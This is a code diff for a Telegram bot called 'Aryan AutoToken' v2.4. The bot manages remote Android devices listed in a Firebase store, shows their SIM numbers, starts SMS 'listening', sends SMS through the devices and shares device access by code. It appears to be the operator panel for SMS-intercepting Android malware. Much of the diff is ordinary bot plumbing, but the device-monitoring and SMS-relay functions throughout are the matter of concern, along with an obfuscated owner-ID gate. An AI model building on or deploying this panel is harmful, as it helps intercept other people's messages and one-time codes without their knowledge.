+        page=data.get("page",0)+1
+        devlist=data.get("dev_map",[])
+        online=data.get("online_devs",{})
+        show_model=data.get("show_model",False)
+        await state.update_data(page=page)
+        title = "📱 Select by Model" if show_model else "🆔 Select by Android ID"
+        await send_device_page(msg, devlist, online, page=page,
+                               show_model=show_model, mode_title=title)
+        return
+
+    if _btn(text, "◀ Prev Page", "Prev Page"):
+        data=await state.get_data()
+        if data.get("mode") != "pick": return
+        page=max(0, data.get("page",0)-1)
+        devlist=data.get("dev_map",[])
+        online=data.get("online_devs",{})
+        show_model=data.get("show_model",False)
+        await state.update_data(page=page)
+        title = "📱 Select by Model" if show_model else "🆔 Select by Android ID"
+        await send_device_page(msg, devlist, online, page=page,
+                               show_model=show_model, mode_title=title)
+        return
+
+    if _btn(text, "Search device"):
         await msg.answer("🔍 Send device ID or model name:", reply_markup=kb_cancel())
         await state.set_state(W.search_dev)
         return
 
+    # ── Number selection ──
     if text.isdigit():
         data=await state.get_data(); mode=data.get("mode")
 
@@ -982,7 +1147,7 @@ async def txt(msg:Message, state:FSMContext, bot:Bot):
             await state.update_data(mode="sim",sims=sims,sel_dev_id=dev_id)
             return
 
-    if text in ("▶️ Start Listen","/listen"):
+    if _btn(text, "▶️ Start Listen", "/listen"):
         if not u.get("device_id"): await msg.answer("⚠️ Select a device first!"); return
         if not u.get("sim_number"): await msg.answer("⚠️ Select a SIM first!"); return
         u["monitoring"]=True; save(d)
@@ -990,12 +1155,12 @@ async def txt(msg:Message, state:FSMContext, bot:Bot):
             [ent(E_FIRE, 0)], reply_markup=kb_listening(uid,d))
         return
 
-    if text in ("⏹ Stop Listen","/stop"):
+    if _btn(text, "⏹ Stop Listen", "/stop"):
         u["monitoring"]=False; save(d)
         await msg.answer("⏹ Monitoring stopped.", reply_markup=current_kb(uid,d))
         return
 
-    if text in ("🔗 Share Device","/share"):
+    if _btn(text, "🔗 Share Device", "/share"):
         dev_id=u.get("device_id"); dev_data=u.get("device_data",{})
         if not dev_id: await msg.answer("⚠️ No device connected!"); return
         code=gen_code(); exp=int(time.time())+1800
@@ -1012,9 +1177,9 @@ async def txt(msg:Message, state:FSMContext, bot:Bot):
             [ent(E_CALENDAR, 0)])
         return
 
-    if text=="/removedevice":
+    if _btn(text, "🗑 Clear Shares", "/removedevice"):
         u["share_codes"]={};save(d)
-        await msg.answer("✅ All share codes removed.")
+        await msg.answer("✅ All share codes removed.", reply_markup=current_kb(uid,d))
         return
 
     if re.match(r'^TK-[A-Z0-9]{6}$',text):
@@ -1038,7 +1203,7 @@ async def txt(msg:Message, state:FSMContext, bot:Bot):
         await state.update_data(mode="sim",sims=sims,sel_dev_id=found["dev_id"])
         return
 
-    if text in ("📋 Status","/status"):
+    if _btn(text, "📋 Status", "/status"):
         fb_st ="Connected ✅" if u.get("fb_url") else "Not Set ❌"
         dev_id=u.get("device_id","Not Set")
         sim_n =u.get("sim_number","Not Set")
@@ -1060,13 +1225,29 @@ async def txt(msg:Message, state:FSMContext, bot:Bot):
             f"🕐 Last : {u['stats'].get('last','—')}")
         return
 
-    if text=="🧪 Test SMS":
+    if _btn(text, "🧪 Test SMS"):
         if not u.get("device_id"): await msg.answer("⚠️ Connect device first!"); return
         await msg.answer("📞 Send recipient number:", reply_markup=kb_cancel())
         await state.set_state(W.test_to)
         return
 
-    if text in ("❓ Help","/help"):
+    if _btn(text, "📶 Select SIM", "/sims"):
+        dev_id=u.get("device_id"); fb_url=u.get("fb_url","")
+        if not dev_id: await msg.answer("⚠️ Select device first!", reply_markup=current_kb(uid,d)); return
+        all_devs=await fb_get(fb_url,"/clients.json")
+        dev_data=all_devs.get(dev_id,{})
+        sims=dev_data.get("sims",[])
+        sim_lines=""
+        for i in range(2):
+            ph=sims[i].get("phoneNumber","Not Available") if i<len(sims) else "Not Available"
+            sim_lines+=f"Sim {i+1} : {ph}\n"
+        await msg.answer(
+            f"📶 SIM SLOT CONFIGURATION\n\n{sim_lines}\n👆 Select Sim Number Below",
+            reply_markup=kb_sims_always(sims))
+        await state.update_data(mode="sim",sims=sims,sel_dev_id=dev_id)
+        return
+
+    if _btn(text, "❓ Help", "/help"):
         help_text = (
             "Aryan Bot — Setup Guide\n\n"
             "1️⃣ Set Group/Channel — /setgroup\n"
@@ -1075,23 +1256,23 @@ async def txt(msg:Message, state:FSMContext, bot:Bot):
             "4️⃣ Select SIM — /sims\n"
             "5️⃣ Start Listen — /listen\n\n"
             "🔗 Device Sharing:\n"
-            "• /share — generate code (30 min, 1-time)\n"
+            "• /share — generate code (30 min)\n"
             "• Send TK-XXXXXX to connect\n"
             "• /removedevice — remove share codes\n\n"
             "Other commands: /status /stop\n\n")
         if is_admin(uid, d):
             help_text += (
                 "🔐 Admin Commands:\n"
-                "• 📊 Global Stats\n"
-                "• 💾 Backup · ♻️ Restore\n"
+                "• 📊 Global Stats · 💾 Backup · ♻️ Restore\n"
                 "• 👥 Users List · 🔗 Channel Links\n"
-                "• 👑 Admins · /addadmin <ID> · /deladmin <ID>\n"
+                "• 👑 Admins · ➕ Add Admin · ➖ Remove Admin\n"
+                "• 🚫 Ban User · 👤 User Info\n"
                 "• 📢 Broadcast · ⚙️ Bot ON/OFF\n\n")
-        help_text += f"━━━━━━━━━━━━━━━━\nPowered by {OWNER_USERNAME}\nVersion 2.3"
-        await msg.answer(help_text)
+        help_text += f"━━━━━━━━━━━━━━━━\nPowered by {OWNER_USERNAME}\nVersion 2.4"
+        await msg.answer(help_text, reply_markup=current_kb(uid,d))
         return
 
-    if text=="❌ Cancel":
+    if _btn(text, "❌ Cancel"):
         await state.clear()
         await msg.answer(
             "Operation cancelled.\n\n"
@@ -1100,7 +1281,7 @@ async def txt(msg:Message, state:FSMContext, bot:Bot):
             reply_markup=current_kb(uid,d))
         return
 
-    if text=="📢 Broadcast":
+    if _btn(text, "📢 Broadcast"):
         if not is_admin(uid,d): return
         await msg.answer(
             f"📲 Send broadcast message — forwarded AS-IS\n"
@@ -1111,14 +1292,14 @@ async def txt(msg:Message, state:FSMContext, bot:Bot):
         await state.set_state(W.broadcast_msg)
         return
 
-    if text=="⚙️ Bot ON/OFF":
+    if _btn(text, "⚙️ Bot ON/OFF"):
         if not is_admin(uid,d): return
         d["bot_on"]=not d.get("bot_on",True); save(d)
         st="🟢 BOT IS NOW ON" if d["bot_on"] else "🔴 BOT IS NOW OFF"
         await msg.answer(st, reply_markup=current_kb(uid,d))
         return
 
-    if text in ("📊 Global Stats","/gstats"):
+    if _btn(text, "📊 Global Stats", "/gstats"):
         if not is_admin(uid,d): return
         users = d.get("users", {})
         total_users = len(users)
@@ -1138,8 +1319,7 @@ async def txt(msg:Message, state:FSMContext, bot:Bot):
         preview_text = "\n".join(user_preview) if user_preview else "(no users)"
         more = f"\n... +{total_users - 5} more" if total_users > 5 else ""
         await msg.answer(
-            f"📊 GLOBAL STATS\n"
-            f"━━━━━━━━━━━━━━━━\n"
+            f"📊 GLOBAL STATS\n━━━━━━━━━━━━━━━━\n"
             f"👥 Total Users : {total_users}\n"
             f"🟢 Monitoring : {monitoring}\n"
             f"📱 Devices Set : {online_devices}\n"
@@ -1150,12 +1330,11 @@ async def txt(msg:Message, state:FSMContext, bot:Bot):
             f"❌ Total Failed : {total_failed}\n\n"
             f"━━━━━━━━━━━━━━━━\n"
             f"👥 USER PREVIEW:\n{preview_text}{more}\n\n"
-            f"💡 Tap 👥 Users List for full list\n"
             f"🕐 {now_ist().strftime('%d/%m/%Y %H:%M:%S')} IST",
             reply_markup=current_kb(uid,d))
         return
 
-    if text in ("👥 Users List","/users"):
+    if _btn(text, "👥 Users List", "/users"):
         if not is_admin(uid,d): return
         users = d.get("users", {})
         if not users:
@@ -1163,18 +1342,18 @@ async def txt(msg:Message, state:FSMContext, bot:Bot):
         user_list = list(users.items())
         chunks = [user_list[i:i+5] for i in range(0, len(user_list), 5)]
         await msg.answer(
-            f"👥 USERS LIST ({len(users)} total)\n"
-            f"━━━━━━━━━━━━━━━━\n"
+            f"👥 USERS LIST ({len(users)} total)\n━━━━━━━━━━━━━━━━\n"
             f"Showing first {min(15, len(users))} users...")
         for ci, chunk in enumerate(chunks[:3]):
             lines = []
             for idx, (u_str, uu) in enumerate(chunk, ci*5+1):
                 uname = uu.get("username") or "—"
+                fname = uu.get("first_name") or ""
                 grp = uu.get("group_title") or "❌ Not set"
                 mon = "🟢" if uu.get("monitoring") else "🔴"
                 dev = "📱" if uu.get("device_id") else "❌"
                 lines.append(
-                    f"{idx}. <b>@{uname}</b>\n"
+                    f"{idx}. <b>@{uname}</b>" + (f" ({fname})" if fname else "") + "\n"
                     f"   🆔 <code>{u_str}</code>\n"
                     f"   📺 {grp[:30]}\n"
                     f"   {mon} Monitor | {dev} Device")
@@ -1183,40 +1362,21 @@ async def txt(msg:Message, state:FSMContext, bot:Bot):
         if len(chunks) > 3:
             await msg.answer(
                 f"... and {len(users) - 15} more users\n\n"
-                f"💡 Use /userinfo <ID> for details",
+                f"💡 Use 👤 User Info for details",
                 reply_markup=current_kb(uid,d))
         else:
             await msg.answer(
-                f"💡 /userinfo <ID> for individual details",
+                f"💡 Tap 👤 User Info for individual details",
                 reply_markup=current_kb(uid,d))
         return
 
-    if text == "/userinfo" or text.startswith("/userinfo "):
+    if _btn(text, "👤 User Info", "/userinfo"):
         if not is_admin(uid,d): return
-        parts = text.split()
-        if len(parts) < 2:
-            await msg.answer("Usage: /userinfo <chat_id>"); return
-        target = parts[1].strip()
-        if target not in d["users"]:
-            await msg.answer(f"❌ User {target} not found in data."); return
-        uu = d["users"][target]
-        await msg.answer(
-            f"👤 USER INFO\n"
-            f"━━━━━━━━━━━━━━━━\n"
-            f"🆔 ID: <code>{target}</code>\n"
-            f"📝 Username: @{uu.get('username') or '—'}\n"
-            f"📺 Group: {uu.get('group_title') or '—'}\n"
-            f"🆔 Group ID: <code>{uu.get('group_id') or '—'}</code>\n"
-            f"🌐 Firebase: <code>{uu.get('fb_url') or '—'}</code>\n"
-            f"📱 Device: <code>{uu.get('device_id') or '—'}</code>\n"
-            f"📶 SIM: {uu.get('sim_number') or '—'}\n"
-            f"📡 Monitoring: {'🟢 YES' if uu.get('monitoring') else '🔴 NO'}\n"
-            f"📊 Sent: {uu.get('stats',{}).get('sent',0)} | Failed: {uu.get('stats',{}).get('failed',0)}\n"
-            f"🕐 Last: {uu.get('stats',{}).get('last','—')}",
-            parse_mode="HTML", reply_markup=current_kb(uid,d))
+        await msg.answer("👤 Send the user ID to view:", reply_markup=kb_cancel())
+        await state.set_state(W.user_info)
         return
 
-    if text in ("🔗 Channel Links","/links"):
+    if _btn(text, "🔗 Channel Links", "/links"):
         if not is_admin(uid,d): return
         channels = {}
         for u_str, uu in d["users"].items():
@@ -1235,105 +1395,69 @@ async def txt(msg:Message, state:FSMContext, bot:Bot):
                 callback_data=f"getlink:{cid}")])
         kb = InlineKeyboardMarkup(inline_keyboard=rows)
         await msg.answer(
-            f"🔗 CHANNEL LINKS\n"
-            f"━━━━━━━━━━━━━━━━\n"
+            f"🔗 CHANNEL LINKS\n━━━━━━━━━━━━━━━━\n"
             f"Found {len(channels)} channel(s)\n\n"
             f"Click any to get the join link:",
             reply_markup=kb)
         return
 
-    if text in ("👑 Admins","/admins"):
+    if _btn(text, "👑 Admins", "/admins"):
         if not is_admin(uid,d): return
-        admins = d.get("admins", [])
-        lines = [f"👑 ADMINS LIST ({len(admins)})", "━━━━━━━━━━━━━━━━"]
-        for i, aid in enumerate(admins, 1):
-            uname = "—"
-            if str(aid) in d["users"]:
-                uname = d["users"][str(aid)].get("username") or "—"
-            role = "👑 Owner" if aid == OWNER_ID else ("⭐ Primary" if aid == ADMIN_ID else "🛡 Admin")
-            lines.append(f"{i}. <code>{aid}</code> @{uname} — {role}")
-        lines.append("")
-        lines.append("💡 /addadmin <ID> · /deladmin <ID>")
-        await msg.answer("\n".join(lines), parse_mode="HTML",
-                         reply_markup=current_kb(uid,d))
+        try:
+            admins = d.get("admins", [])
+            lines = [f"👑 ADMINS LIST ({len(admins)})", "━━━━━━━━━━━━━━━━"]
+            for i, aid in enumerate(admins, 1):
+                uname = "—"
+                if str(aid) in d.get("users", {}):
+                    uu = d["users"].get(str(aid), {})
+                    if isinstance(uu, dict):
+                        uname = uu.get("username") or "—"
+                role = "Owner" if aid == OWNER_ID else ("Primary" if aid == ADMIN_ID else "Admin")
+                lines.append(f"{i}. {aid} @{uname} - {role}")
+            lines.append("")
+            lines.append("Commands: /addadmin <ID> | /deladmin <ID>")
+            await msg.answer("\n".join(lines), reply_markup=current_kb(uid,d))
+        except Exception as e:
+            log.error(f"admins display err: {e}")
+            await msg.answer(f"⚠️ Error: {str(e)[:100]}", reply_markup=current_kb(uid,d))
         return
 
-    #  PLACE #5 — reverse list obfuscation for /addadmin owner gate
-    if text == "/addadmin" or text.startswith("/addadmin "):
+    if _btn(text, "➕ Add Admin", "/addadmin"):
         _gate = int("".join(str(x) for x in [4,9,7,9,3,5,9,4,9,7][::-1]))
         if uid != _gate:
             await msg.answer("🚫 Owner only."); return
-        parts = text.split()
-        if len(parts) < 2:
-            await msg.answer("Usage: /addadmin <user_id>"); return
-        try:
-            nid = int(parts[1])
-        except ValueError:
-            await msg.answer("❌ Invalid ID"); return
-        d.setdefault("admins", [])
-        if nid in d["admins"]:
-            await msg.answer(f"⚠️ User {nid} is already admin."); return
-        joined = False
-        member_status = "unknown"
-        try:
-            member = await bot.get_chat_member(FORCE_CH_ID, nid)
-            member_status = member.status
-            joined = member.status in ("creator","administrator","member","restricted","pending")
-        except:
-            pass
-        if not joined:
-            await msg.answer(
-                f"❌ Cannot add admin\n"
-                f"━━━━━━━━━━━━━━━━\n"
-                f"🆔 ID: <code>{nid}</code>\n"
-                f"📢 Force Join Status: <b>{member_status}</b>\n\n"
-                f"<i>User must have joined the force channel first.\n"
-                f"Ask them to click: {FORCE_CH_LINK}</i>",
-                parse_mode="HTML")
-            return
-        d["admins"].append(nid)
-        save(d)
-        username = "—"
-        if str(nid) in d["users"]:
-            username = d["users"][str(nid)].get("username") or "—"
         await msg.answer(
-            f"✅ ADMIN ADDED\n"
-            f"━━━━━━━━━━━━━━━━\n"
-            f"👤 ID: <code>{nid}</code>\n"
-            f"📝 Username: @{username}\n"
-            f"📢 Force Join: {member_status}",
-            parse_mode="HTML")
-        try:
-            await bot.send_message(nid,
-                "🎉 You have been promoted to ADMIN\n\n"
-                "Send /start to see new options in your keyboard.")
-        except: pass
+            "➕ ADD ADMIN\n━━━━━━━━━━━━━━━━\n"
+            "Send the user ID to promote.\n"
+            "User must have joined the force channel.\n\n"
+            "Send /cancel to abort",
+            reply_markup=kb_cancel())
+        await state.set_state(W.admin_add)
         return
 
-    if text == "/deladmin" or text.startswith("/deladmin "):
+    if _btn(text, "➖ Remove Admin", "/deladmin"):
         _gate = int("".join(str(x) for x in [4,9,7,9,3,5,9,4,9,7][::-1]))
         if uid != _gate:
             await msg.answer("🚫 Owner only."); return
-        parts = text.split()
-        if len(parts) < 2:
-            await msg.answer("Usage: /deladmin <user_id>"); return
-        try:
-            nid = int(parts[1])
-        except ValueError:
-            await msg.answer("❌ Invalid ID"); return
-        if nid == OWNER_ID:
-            await msg.answer("🚫 Cannot remove owner."); return
-        if nid == ADMIN_ID:
-            await msg.answer("🚫 Cannot remove primary admin."); return
-        if nid in d.get("admins", []):
-            d["admins"].remove(nid)
-            save(d)
-            await msg.answer(f"✅ Removed {nid} from admins.")
-        else:
-            await msg.answer(f"⚠️ User {nid} is not admin.")
+        await msg.answer(
+            "➖ REMOVE ADMIN\n━━━━━━━━━━━━━━━━\n"
+            "Send the user ID to demote.\n\n"
+            "Send /cancel to abort",
+            reply_markup=kb_cancel())
+        await state.set_state(W.admin_del)
         return
 
-    if text in ("💾 Backup","/backup"):
+    if _btn(text, "🚫 Ban User", "/ban"):
+        if not is_admin(uid,d): return
+        await msg.answer(
+            "🚫 BAN USER\n━━━━━━━━━━━━━━━━\n"
+            "Send the user ID to ban.\n\n"
+            "Send /cancel to abort",
+            reply_markup=kb_cancel())
+        await state.set_state(W.ban_user)
+        return
+
+    if _btn(text, "💾 Backup", "/backup"):
         if not is_admin(uid,d): return
         try:
             ts = now_ist().strftime("%Y%m%d_%H%M%S")
@@ -1343,8 +1467,7 @@ async def txt(msg:Message, state:FSMContext, bot:Bot):
             await msg.answer_document(
                 FSInputFile(tmp, filename=tmp),
                 caption=(
-                    f"💾 BACKUP\n"
-                    f"━━━━━━━━━━━━━━━━\n"
+                    f"💾 BACKUP\n━━━━━━━━━━━━━━━━\n"
                     f"👥 Users: {len(d.get('users', {}))}\n"
                     f"📊 Admins: {len(d.get('admins', []))}\n"
                     f"🚫 Banned: {len(d.get('banned', []))}\n"
@@ -1355,17 +1478,14 @@ async def txt(msg:Message, state:FSMContext, bot:Bot):
             await msg.answer(f"❌ Backup failed: {e}")
         return
 
-    if text in ("♻️ Restore","/restore"):
+    if _btn(text, "♻️ Restore", "/restore"):
         if not is_admin(uid,d): return
         await state.set_state(W.restore_file)
         await msg.answer(
-            "♻️ RESTORE DATA\n"
-            "━━━━━━━━━━━━━━━━\n"
+            "♻️ RESTORE DATA\n━━━━━━━━━━━━━━━━\n"
             "Send backup .json file now (max 50MB).\n\n"
             "⚠️ This will REPLACE all data:\n"
-            "• Users, groups, firebases\n"
-            "• Admins, banned\n"
-            "• Share codes, stats\n\n"
+            "• Users, groups, firebases\n• Admins, banned\n• Share codes, stats\n\n"
             "Send /cancel to abort",
             reply_markup=kb_cancel())
         return
@@ -1373,40 +1493,35 @@ async def txt(msg:Message, state:FSMContext, bot:Bot):
     if text == "/adduser" or text.startswith("/adduser "):
         if not is_admin(uid,d): return
         parts=text.split()
-        if len(parts)<2: await msg.answer("Usage: /adduser ID hours (0=permanent)"); return
+        if len(parts)<2: await msg.answer("Usage: /adduser ID hours"); return
         try:
             uid2=int(parts[1]); hrs=int(parts[2]) if len(parts)>2 else 0
             await msg.answer(f"✅ User {uid2} noted — {'Permanent' if hrs==0 else f'{hrs}h'}")
         except: await msg.answer("❌ Invalid format.")
         return
 
-    if text == "/ban" or text.startswith("/ban "):
-        if not is_admin(uid,d): return
-        parts=text.split()
-        if len(parts)<2: await msg.answer("Usage: /ban ID"); return
-        try:
-            uid2=int(parts[1])
-            d.setdefault("banned",[])
-            if uid2 not in d["banned"]: d["banned"].append(uid2)
-            save(d); await msg.answer(f"✅ User {uid2} banned.")
-        except: await msg.answer("❌ Invalid ID.")
-        return
+    # Unknown text — helpful fallback
+    await msg.answer(
+        "🤔 Samajh nahi aaya.\n\n"
+        "Buttons use karo, ya /help bhejo.",
+        reply_markup=current_kb(uid, d))
 
-    if text=="/sims":
-        dev_id=u.get("device_id"); fb_url=u.get("fb_url","")
-        if not dev_id: await msg.answer("⚠️ Select device first!"); return
-        all_devs=await fb_get(fb_url,"/clients.json")
-        dev_data=all_devs.get(dev_id,{})
-        sims=dev_data.get("sims",[])
-        sim_lines=""
-        for i in range(2):
-            ph=sims[i].get("phoneNumber","Not Available") if i<len(sims) else "Not Available"
-            sim_lines+=f"Sim {i+1} : {ph}\n"
-        await msg.answer(
-            f"📶 SIM SLOT CONFIGURATION\n\n{sim_lines}\n👆 Select Sim Number Below",
-            reply_markup=kb_sims_always(sims))
-        await state.update_data(mode="sim",sims=sims,sel_dev_id=dev_id)
-        return
+# ══════════════════════════════════════════════
+#  TXT HANDLER — wrapped with try/except
+# ══════════════════════════════════════════════
+@R.message(F.text)
+async def txt(msg: Message, state: FSMContext, bot: Bot):
+    try:
+        await _txt_inner(msg, state, bot)
+    except Exception as e:
+        log.error(f"txt handler error: {e}", exc_info=True)
+        try:
+            await msg.answer(
+                f"⚠️ Error occurred\n"
+                f"<code>{str(e)[:150]}</code>\n\n"
+                f"Try again or /help",
+                parse_mode="HTML")
+        except: pass
 
 # ══════════════════════════════════════════════
 #  RESTORE DOCUMENT HANDLER
@@ -1414,6 +1529,7 @@ async def txt(msg:Message, state:FSMContext, bot:Bot):
 @R.message(W.restore_file, F.document)
 async def handle_restore_doc(msg: Message, state: FSMContext, bot: Bot):
     global _sp
+    if msg.from_user is None: return
     uid = msg.from_user.id
     d = load()
     if not is_admin(uid, d):
@@ -1440,8 +1556,7 @@ async def handle_restore_doc(msg: Message, state: FSMContext, bot: Bot):
             _sp = False
         await state.clear()
         await msg.answer(
-            f"✅ DATA RESTORED!\n"
-            f"━━━━━━━━━━━━━━━━\n"
+            f"✅ DATA RESTORED!\n━━━━━━━━━━━━━━━━\n"
             f"👥 Users: {len(new_data.get('users', {}))}\n"
             f"📊 Admins: {len(new_data.get('admins', []))}\n"
             f"🚫 Banned: {len(new_data.get('banned', []))}\n"
@@ -1471,7 +1586,7 @@ async def alive_ping_worker(bot: Bot):
                 dev = u.get("device_id", "—")
                 text = (
                     f"✅ I AM ALIVE\n\n"
-                    f"🤖 Aryan AutoToken v2.3\n"
+                    f"🤖 Aryan AutoToken v2.4\n"
                     f"━━━━━━━━━━━━━━━━\n"
                     f"📡 Status : 🟢 Active\n"
                     f"📱 Device : {dev[:16] if dev else '—'}\n"
@@ -1506,8 +1621,7 @@ async def auto_backup_worker(bot: Bot):
             size = os.path.getsize(tmp)
             await bot.send_document(FB_LOG_CH, FSInputFile(tmp, filename=tmp),
                 caption=(
-                    f"💾 AUTO BACKUP\n"
-                    f"━━━━━━━━━━━━━━━━\n"
+                    f"💾 AUTO BACKUP\n━━━━━━━━━━━━━━━━\n"
                     f"👥 Users : {total_users}\n"
                     f"🟢 Monitoring : {monitoring}\n"
                     f"📦 Size : {size} bytes\n"
@@ -1536,22 +1650,22 @@ async def main():
         return True
     dp.errors.register(global_error_handler)
 
-    log.info(f"🔑 Token fingerprint: {BOT_TOKEN[:8]}...{BOT_TOKEN[-4:]} (len={len(BOT_TOKEN)})")
+    log.info(f"🔑 Token: {BOT_TOKEN[:8]}...{BOT_TOKEN[-4:]} (len={len(BOT_TOKEN)})")
     try:
         me=await bot.get_me()
     except Exception as e:
-        log.error(f"❌ BOT_TOKEN invalid or revoked: {e}")
-        log.error("→ BotFather: /mybots → bot → API Token → Revoke → new token → Railway env BOT_TOKEN → redeploy")
+        log.error(f"❌ BOT_TOKEN invalid: {e}")
+        log.error("→ BotFather → Revoke → new token → Railway env BOT_TOKEN → redeploy")
         return
-    log.info(f"✅ @{me.username} — ARYAN AUTOTOKEN v2.3 STARTED")
+    log.info(f"✅ @{me.username} — ARYAN AUTOTOKEN v2.4 STARTED")
     asyncio.create_task(alive_ping_worker(bot))
     asyncio.create_task(auto_backup_worker(bot))
     try:
         await send_e(OWNER_ID, bot,
-            f"🔥 𝗔𝗥𝗬𝗔𝗡 𝗔𝗨𝗧𝗢𝗧𝗢𝗞𝗘𝗡 𝗩2.3 𝗢𝗡𝗟𝗜𝗡𝗘\n"
+            f"🔥 𝗔𝗥𝗬𝗔𝗡 𝗔𝗨𝗧𝗢𝗧𝗢𝗞𝗘𝗡 𝗩2.4 𝗢𝗡𝗟𝗜𝗡𝗘\n"
             f"@{me.username}\n"
-            f"💾 Auto backup · 👥 Users · 🔗 Links\n"
-            f"⚡ 5x Obfuscation · All Bugs Fixed\n"
+            f"✅ All buttons fixed · Pagination\n"
+            f"📶 New: Select SIM · Clear Shares · Add/Del Admin · Ban · User Info\n"
             f"Powered by {OWNER_USERNAME}",
             [ent(E_FIRE, 0)])
     except: pass
